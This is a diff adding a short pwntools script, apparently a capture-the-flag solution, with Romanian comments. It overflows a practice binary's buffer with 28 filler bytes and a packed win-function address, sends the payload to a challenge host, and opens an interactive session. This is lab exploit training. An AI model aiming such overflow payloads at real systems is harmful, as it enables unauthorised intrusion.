@@ -1,0 +1,20 @@
+#!/usr/bin/python3
+from pwn import *
+
+binary_path = './vuln'
+context.binary = binary_path
+
+HOST = 'xebec.cylabacademy.net'
+PORT = 17109  # înlocuiești cu portul challenge-ului
+
+# Local:
+# p = process(binary_path)
+
+# Remote (în locul lui netcat):
+p = remote(HOST, PORT)
+
+win_addr = p32(0x126f)
+payload = b'A' * 28 + win_addr
+
+p.sendlineafter(b'Input: ', payload)
+p.interactive()
